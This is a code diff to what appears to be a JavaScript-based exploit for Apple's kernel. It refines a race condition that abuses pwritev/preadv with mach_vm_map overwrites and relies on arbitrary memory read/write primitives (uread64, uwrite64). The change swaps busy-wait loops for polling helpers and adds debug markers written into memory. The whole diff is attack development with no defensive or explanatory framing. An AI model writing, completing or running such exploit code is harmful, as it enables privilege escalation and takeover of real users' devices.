@@ -780,6 +780,14 @@
     uwrite64(go_sync_ptr, 1n);
     uwrite64(_marker_surface + 0x3F08n, 0x4950573033000000n); // "IPW03\0\0\0" — after free thread signaled
   }
+  // Main-thread polling: read64 uses control_array (BigUint64Array),
+  // free_thread's uread64 uses control_array_8 (different BigUint64Array) — NO conflict!
+  function mt_poll_zero(addr) {
+    while (read64(addr) != 0n) {}
+  }
+  function mt_poll_nonzero(addr) {
+    while (read64(addr) == 0n) {}
+  }
   let iov = calloc(1n, 0x10n);
   let highiest_success_idx = 0n;
   let success_read_count = 0n;
@@ -799,7 +807,7 @@
       uwrite64(_marker_surface + 0x3F10n, 0x5241433200000000n + (try_idx << 40n)); // "RAC2<try>"
       w = pwritev(read_fd, iov, 1n, 0x3f00n);
       uwrite64(_marker_surface + 0x3F10n, 0x5241433300000000n + (try_idx << 40n)); // "RAC3<try>"
-      while (uread64(race_sync_ptr) == 1n);
+      mt_poll_zero(race_sync_ptr);
       uwrite64(_marker_surface + 0x3F10n, 0x5241433400000000n + (try_idx << 40n)); // "RAC4<try>"
       kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
       uwrite64(_marker_surface + 0x3F10n, 0x5241433500000000n + (try_idx << 40n)); // "RAC5<try>"
@@ -848,7 +856,7 @@
     for (let try_idx = 0n; try_idx < 20n; try_idx++) {
       uwrite64(race_sync_ptr, 1n);
       preadv(write_fd, iov, 1n, 0x3f00n);
-      while (uread64(race_sync_ptr) == 1n);
+      mt_poll_zero(race_sync_ptr);
       kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
       if (kr != KERN_SUCCESS) {
         LOG("[-] mach_vm_map failed!!!");
